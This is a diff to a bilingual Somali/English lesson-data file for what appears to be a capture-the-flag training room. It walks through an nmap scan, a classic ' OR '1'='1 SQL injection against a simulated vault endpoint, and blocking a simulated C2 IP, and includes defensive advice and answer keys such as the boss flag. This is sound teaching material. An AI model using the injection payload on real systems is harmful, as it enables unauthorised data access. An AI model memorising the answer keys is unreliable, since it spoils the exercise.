+            en: 'What It Is: Unhardened Vault Lookup Endpoint on Port 8080',
           },
           body: {
-            so: 'Geli \' OR \'1\'=\'1 sanduuqa Titan Portal gudaha Lab-ka si aad u soo saarto labada saf: admin_root (oo wata calanka) iyo soc_relay (oo muujinaya IP-ga xogta xadayaa).',
-            en: 'Submit \' OR \'1\'=\'1 in Phase 2 of the Boss Machine to extract row 1 (admin_root flag) and row 2 (c2_outbound IP).',
+            so: 'Titan Portal wuxuu bixiyaa endpoint lagu raadiyo kaydka (/api/vault) kaasoo si toos ah ugu xiran database-ka gudaha. Maadaama aan loo isticmaalin Parameterized Query, xog kasta oo la geliyo waxay beddeli kartaa amarka database-ka.',
+            en: 'Titan Portal exposes a vault query endpoint (/api/vault) wired directly to a backend SQL table. Because user parameters are concatenated directly into the query string, SQL syntax payloads gain full read access to every row.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta & Sida Weerarku u Dhaco: Daabacaadda Miiska Vault',
+            en: 'Why It Happens: Boolean Bypass Exposes Secrets & C2 Telemetry',
+          },
+          body: {
+            so: 'Marka aad Marxaladda 2 ku qorto \' OR \'1\'=\'1, database-ku wuxuu soo celiyaa labada saf: safka 1-aad (admin_root) oo wata calanka sirta ah ee Boss-ka, iyo safka 2-aad (soc_relay) oo muujinaya IP-ga dibadda ah ee xogta lagu xadayo.',
+            en: 'Submitting \' OR \'1\'=\'1 in Phase 2 dumps both vault rows: row 1 (admin_root) containing the Boss Flag, and row 2 (soc_relay) revealing the external attacker C2 IP receiving stolen archives.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Parameterization & Secret Vaults',
+            en: 'How to Defend: Query Binding & Dedicated Secrets Managers',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, ha ku kaydin calamo, API keys, ama sirta root gudaha miisas ay bogagga web-ku akhrin karaan. Adeegso Parameterized Queries ($1), ku xir API-ga aqoonsi adag (JWT/RBAC), kuna kaydi sirta Vault gooni ah sida HashiCorp Vault.',
+            en: 'Never store administrative secrets inside user-queryable web database tables. Enforce parameterized queries ($1), require strong role-based authentication on internal APIs, and store sensitive credentials in dedicated secrets managers (e.g., HashiCorp Vault or Cloud KMS).',
           },
         },
       ],
@@ -1352,20 +1773,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Phase 4: Blocking Egress C2 Exfiltration in SIEM',
       },
       summary: {
-        so: 'Aqoonso IP-ga dibadda ah ee /vault_dump.tar.gz u xadayaa una samee Firewall BLOCK.',
-        en: 'Inspect the live SIEM alert line to pinpoint the external exfiltration IP and block it.',
+        so: 'Baro sababta Egress Filtering uu muhiim ugu yahay joojinta xatooyada xogta (/vault_dump.tar.gz) iyo sida SIEM-ka looga xannibo IP-ga C2 (198.51.100.77).',
+        en: 'Understand why outbound egress filtering is critical to stop active data theft (/vault_dump.tar.gz) and how to block the C2 server IP (198.51.100.77) in the capstone SIEM.',
       },
       diagramType: 'siem',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Joojinta Xatooyada Xogta (Egress Containment)',
-            en: 'Halting Data Exfiltration to C2',
+            so: 'Waa maxay Egress Data Exfiltration?',
+            en: 'What It Is: Unauthorized Outbound Transfers to External C2',
           },
           body: {
-            so: 'Log-ga SIEM wuxuu muujinayaa: 10.10.9.50 → 198.51.100.77:443 EXFIL /vault_dump.tar.gz. Ku xannib 198.51.100.77 Marxaladda 4.',
-            en: 'The SIEM alert reads 10.10.9.50 → 198.51.100.77:443 EXFIL /vault_dump.tar.gz. Enter 198.51.100.77 in Phase 4 to block it.',
+            so: 'Egress Exfiltration waa marka server la jabsaday uu xogta shirkadda (sida /vault_dump.tar.gz) dibadda ugu diro mashiin uu maamulo weeraryahanku (Command & Control Server). Inkasta oo shirkadaha badankoodu ilaaliyaan xogta soo galaysa (Inbound), inta badan waxay illaaween xakamaynta xogta baxaysa (Outbound/Egress).',
+            en: 'Egress exfiltration occurs when a compromised internal server pushes sensitive archives (/vault_dump.tar.gz) outward to an attacker-controlled Command & Control (C2) host. Many teams filter inbound traffic heavily while leaving outbound Port 443 unrestricted.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacdo: La-Socodka SIEM Alert Line-ka',
+            en: 'Why It Happens: Tracing 10.10.9.50 → 198.51.100.77:443',
+          },
+          body: {
+            so: 'Log-ga SIEM ee mashiinka Boss-ka wuxuu diiwaangeliyay: "10.10.9.50 → 198.51.100.77:443 EXFIL /vault_dump.tar.gz". Tani waxay caddeynaysaa in kaydka shirkadda si firfircoon loogu dirayo IP-ga dibadda ah ee 198.51.100.77.',
+            en: 'The live SIEM alert reads "10.10.9.50 → 198.51.100.77:443 EXFIL /vault_dump.tar.gz", confirming active archive theft from titan-core-01 toward external C2 IP 198.51.100.77.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Strict Egress ACLs & TLS Inspection',
+            en: 'How to Defend: Egress Allowlisting & Immediate IP Containment',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, server-rada kaydka (Vault DBs) waa inaanay marna lahaan internet outbound furan—kaliya waxay la hadli karaan IP-yo kooban (Egress Allowlist). Isla marka SIEM-ku soo saaro alert-ka xatooyada, ku xannib 198.51.100.77 adigoo adeegsanaya Firewall BLOCK, kadibna dib u beddel furayaasha sirta ee kaydka.',
+            en: 'Production vault servers should never have unrestricted outbound internet access—enforce strict outbound allowlists, block 198.51.100.77 immediately at the firewall/proxy upon SIEM detection, and rotate all exposed database credentials.',
           },
         },
       ],
@@ -1379,8 +1822,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '___.__.___.__', en: '___.__.___.__' },
           acceptedAnswers: ['198.51.100.77'],
           hint: {
-            so: 'Eeg Tallaabada 1: 198.51.100.__.',
-            en: 'Check Step 1: 198.51.100.__.',
+            so: 'Eeg Tallaabada 2: 198.51.100.__.',
+            en: 'Check Step 2: 198.51.100.__.',
           },
           xpReward: 20,
         },
@@ -1394,20 +1837,43 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Complete Operation Blackout & Submit Boss Flag',
       },
       summary: {
-        so: 'Fur Lab-ka Boss-ka (Open Lab), dhameystir dhammaan 4-ta marxaladood, kadibna hoos ku hubi calanka ugu dambeeya.',
-        en: 'Click Open Lab to complete all 4 stages on titan-core-01 and submit the final Boss Flag below for +150 XP.',
+        so: 'Adeegso konsoolka Boss Machine-ka midigta ku yaalla si aad u marto dhammaan 4-ta marxaladood (Nmap → SQLi → Verify Flag → SIEM Block) una gudbiso calanka ugu dambeeya.',
+        en: 'Complete all 4 sequential phases inside the dark Boss Machine console on the right—Recon, Titan Portal SQLi, Flag Verification, and SIEM Egress Containment—then submit the Boss Flag below.',
       },
       diagramType: 'capstone',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Gudbinta Calanka Ugu Dambeeya (+150 XP)',
-            en: 'Verify the Boss Machine Flag (+150 XP)',
+            so: 'Marxaladda 1 & 2 — Nmap Scan & Titan Portal SQLi',
+            en: 'Step 1 — Scan 10.10.9.50 and Exploit Port 8080 SQLi',
           },
           body: {
-            so: 'Markaad Marxaladda 2 SQLi ka hesho calanka GAASHAAN{...}, ku qor sanduuqa hoose kadibna guji Hubi (Check).',
-            en: 'Once Phase 2 reveals the GAASHAAN{...} flag from admin_root, enter it below and click Check.',
+            so: 'Marxaladda 1 ee midigta ku qor "nmap -sV 10.10.9.50", kadibna Marxaladda 2 ku tijaabi \' OR \'1\'=\'1 si aad u soo saarto calanka GAASHAAN{...} ee admin_root.',
+            en: 'Run "nmap -sV 10.10.9.50" in Phase 1 on the right, then switch to Phase 2 and inject \' OR \'1\'=\'1 to dump the admin_root flag.',
+          },
+          codeSnippet: "nmap -sV 10.10.9.50  -->  ' OR '1'='1",
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Marxaladda 3 & 4 — Xaqiijinta & Xannibaadda 198.51.100.77',
+            en: 'Step 2 — Verify Boss Flag & Block C2 IP in SIEM',
+          },
+          body: {
+            so: 'Geli calanka Marxaladda 3 si aad u xaqiijiso, kadibna Marxaladda 4 geli 198.51.100.77 si aad u xannibto xatooyada xogta.',
+            en: 'Confirm the extracted flag in Phase 3, then enter 198.51.100.77 in Phase 4 to deploy the firewall containment rule.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Gudbinta Calanka Ugu Dambeeya (+150 XP)',
+            en: 'Step 3 — Submit Final Boss Flag (+150 XP)',
+          },
+          body: {
+            so: 'Ku qor calanka GAASHAAN{...} sanduuqa hoose oo guji "Hubi" (Check) si aad u xirto qolka Boss-ka.',
+            en: 'Paste the GAASHAAN{...} flag into the answer box below and click Check to earn +150 XP and complete Operation Blackout.',
           },
         },
       ],
@@ -1424,8 +1890,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           },
           acceptedAnswers: ['GAASHAAN{b0ss_ch41n_pwn3d_2026}'],
           hint: {
-            so: 'Fur Lab-ka, orod Nmap Marxaladda 1, kadibna samee SQLi Marxaladda 2 si aad u aragto calanka.',
-            en: 'Open the Lab, run Nmap in Phase 1, then run SQLi in Phase 2 to dump the Boss flag.',
+            so: 'Orod Nmap Marxaladda 1, kadibna samee SQLi Marxaladda 2 ee konsoolka midigta.',
+            en: 'Run Nmap in Phase 1, then run SQLi in Phase 2 inside the Boss console on the right.',
           },
           xpReward: 150,
           isFlagQuestion: true,
